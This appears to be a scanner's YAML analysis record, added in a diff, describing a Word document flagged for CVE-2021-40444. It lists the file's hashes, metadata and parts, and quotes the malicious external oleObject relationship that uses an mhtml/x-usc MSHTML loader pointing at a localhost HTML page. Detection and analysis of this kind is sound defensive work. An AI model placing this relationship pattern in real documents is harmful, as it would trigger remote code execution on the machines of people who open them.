@@ -1,0 +1,110 @@
+file:
+  name: b8cf93e6794377627ee884a0f0269f36d07e911a4438d969a80baad45e76f6e4
+  sha256: b8cf93e6794377627ee884a0f0269f36d07e911a4438d969a80baad45e76f6e4
+  size: 11831
+  container: ooxml_zip
+  format: docx
+  office_family: word
+  metadata:
+    author: Microsoft
+    last_saved_by: user
+    company: Consumers Association
+    application: Microsoft Office Word
+    created: 2013-10-31T15:25:00Z
+    modified: 2021-08-31T16:47:00Z
+  features:
+    exploit_indicators: true
+    embedded_objects: true
+    external_relationships: true
+  inherited_features:
+    exploit_indicators: true
+    embedded_objects: true
+    external_relationships: true
+  exploits:
+  - cve: CVE-2021-40444
+    location: word/document.xml
+    evidence:
+    - linked htmlfile OLEObject uses relationship id rId6
+    - 'external oleObject relationship target uses mhtml/x-usc MSHTML loader: mhtml:http://127.0.0.1/cve-2021-40444.html!x-usc:http://127.0.0.1/cve-2021-40444.html'
+  relationships:
+  - id: rId1
+    type: officeDocument
+    target: word/document.xml
+  - id: rId2
+    type: core-properties
+    target: docProps/core.xml
+  - id: rId3
+    type: extended-properties
+    target: docProps/app.xml
+  struct:
+  - path: '[Content_Types].xml'
+    sha256: 26201da18a2b735bee149bfb4e3a65ad3716cacecc910373e36e66e0f2237e8c
+    content_type: application/vnd.openxmlformats-package.content-types+xml
+    part_kind: content_types
+  - path: _rels/.rels
+    sha256: e19238d7a71fa7a2490776252686f70e2de6238c87cd509b5e3a3cc07c2ea4df
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: docProps/app.xml
+    sha256: 0a19559906ae13c878243ed37d658abe0bd079778b8623973806a85c6102c2a4
+    content_type: application/vnd.openxmlformats-officedocument.extended-properties+xml
+    part_kind: extended_properties
+  - path: docProps/core.xml
+    sha256: fd17e6a5e2b9ab27f411663786a4110307285a802f4b39371c54ab8a74803598
+    content_type: application/vnd.openxmlformats-package.core-properties+xml
+    part_kind: core_properties
+  - path: word/_rels/document.xml.rels
+    sha256: 714d934120768c2a9749ac1c69d5405063fd15c341da5f08fa260a8dbc26bd21
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: word/document.xml
+    sha256: 3f753c920311ca05d742616ccf9c858d8083266cf877b140078476531792c5a3
+    content_type: application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml
+    part_kind: main_document
+    relationships:
+    - id: rId1
+      type: styles
+      target: word/styles.xml
+    - id: rId2
+      type: settings
+      target: word/settings.xml
+    - id: rId3
+      type: webSettings
+      role: settings
+      target: word/webSettings.xml
+    - id: rId4
+      type: image
+      target: word/media/image1.jpeg
+    - id: rId5
+      type: image
+      target: word/media/image2.wmf
+    - id: rId6
+      type: oleObject
+      target: mhtml:http://127.0.0.1/cve-2021-40444.html!x-usc:http://127.0.0.1/cve-2021-40444.html
+      target_mode: External
+    - id: rId7
+      type: fontTable
+      target: word/fontTable.xml
+    - id: rId8
+      type: theme
+      target: word/theme/theme1.xml
+  - path: word/fontTable.xml
+    sha256: 120aac66e43c50e445922bf8e5f9c6a487d473fa15f4ef9872031246c55526d1
+    content_type: application/vnd.openxmlformats-officedocument.wordprocessingml.fontTable+xml
+    part_kind: font_table
+  - path: word/settings.xml
+    sha256: 99c6e528aacf838ebdfffdc4780cb6a2adb9ec61e7af2a88d91728f30b754038
+    content_type: application/vnd.openxmlformats-officedocument.wordprocessingml.settings+xml
+    part_kind: settings
+  - path: word/styles.xml
+    sha256: e4740b3c4fb52502d65b3b52c7ade190d1411de88088a499f983181af257382a
+    content_type: application/vnd.openxmlformats-officedocument.wordprocessingml.styles+xml
+    part_kind: styles
+  - path: word/theme/theme1.xml
+    sha256: 488a401645c6030b741d7e912aa55ad9ec6b219d36a3247332454c0de867b827
+    content_type: application/vnd.openxmlformats-officedocument.theme+xml
+    part_kind: theme
+  - path: word/webSettings.xml
+    sha256: 3d7800a2ac39a10a7feb274b8c176e6376685e50d46689dbcda4b2ad66eddcf8
+    content_type: application/vnd.openxmlformats-officedocument.wordprocessingml.webSettings+xml
+    part_kind: settings
